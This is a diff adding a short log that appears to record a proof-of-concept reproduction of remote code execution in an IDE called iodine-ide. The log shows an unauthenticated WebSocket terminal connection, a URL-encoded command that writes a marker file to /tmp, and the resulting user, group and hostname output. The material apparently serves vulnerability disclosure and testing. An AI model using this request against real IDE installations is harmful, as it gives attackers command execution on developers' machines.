@@ -1,0 +1,9 @@
+iodine-ide=0.4.9 listener=http://172.31.2.11:33227
+healthStatus=200 body={"ok":true}
+=== unauthenticated WebSocket terminal with attacker Origin ===
+websocketOpen=ws://172.31.2.11:33227/terminal?cmd=id%3B%20hostname%3B%20echo%20REMOTE_WRITE_BY_WS%20%3E%20%2Ftmp%2Fiodine-ide-repro-IRJivM%2Frce-proof.txt
+messageOutput="uid=1000(ubuntu) gid=1000(ubuntu) groups=1000(ubuntu),4(adm),24(cdrom),27(sudo),30(dip),105(lxd),987(docker)\r\n"
+messageOutput="personal-sf\r\n"
+message={"type":"exit","code":0}
+markerExists=true
+markerContent="REMOTE_WRITE_BY_WS\n"
